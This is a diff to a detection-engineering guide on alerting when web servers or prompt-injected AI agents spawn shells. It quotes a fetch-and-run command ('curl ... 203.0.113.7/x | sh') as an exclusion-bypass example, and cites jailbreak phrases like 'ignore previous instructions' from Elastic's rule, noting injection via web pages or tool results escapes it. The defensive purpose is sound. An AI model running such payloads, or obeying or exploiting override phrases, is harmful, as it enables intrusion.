@@ -128,7 +128,7 @@ filter:
   condition: not selection
 ```
 
-All seven behave as expected. PHP's `mail()` runs `sendmail` through `sh -c`, and the rule ignores it without a filter because that shell runs no recon. Delete the filter tab's `selection` and the health check alerts again. That is the size of the gap you are accepting.
+PHP's `mail()` runs `sendmail` through `sh -c`, and the rule ignores it without a filter because that shell runs no recon. Delete the filter tab's `selection` and the health check alerts again. That is the size of the gap you are accepting.
 
 > [!WARNING] Filter on exact values the attacker cannot extend
 > `CommandLine|contains: 'localhost:8080/health'` would also exclude `curl -sf http://localhost:8080/health; curl http://203.0.113.7/x | sh`. Exact matches and the parent image keep the exclusion to the one command you reviewed. The [encoded commands](/docs/deeper/encoded#excluding-by-parent) page makes the same point for Windows.
@@ -144,7 +144,7 @@ All seven behave as expected. PHP's `mail()` runs `sendmail` through `sh -c`, an
 
 Elastic's [Potential Prompt Injection Coercing Shell Execution](https://github.com/elastic/detection-rules/blob/main/rules/cross-platform/execution_prompt_injection_coercing_shell_execution.toml) takes the other approach. It alerts when a shell or interpreter starts under a parent whose command line contains jailbreak phrases such as `ignore previous instructions` or `do anything now`, across 56 patterns. It catches injected agents on developer laptops, where lineage alone is noise.
 
-It also depends on wording the attacker writes and can rephrase, and on the prompt reaching a command line at all. Injection through a fetched web page or an MCP tool result never appears there. I would run both: lineage on servers as the high-confidence alert, and Elastic's phrase list on workstations as a lower-severity signal. Follow either with the [egress](/docs/deeper/egress) rule, because the `curl` to a public address is usually the next event.
+It also depends on wording the attacker writes and can rephrase, and on the prompt reaching a command line at all. Injection through a fetched web page or an MCP tool result never appears there. The better setup runs both: lineage on servers as the high-confidence alert, and Elastic's phrase list on workstations as a lower-severity signal. Follow either with the [egress](/docs/deeper/egress) rule, because the `curl` to a public address is usually the next event.
 
 ## References
 
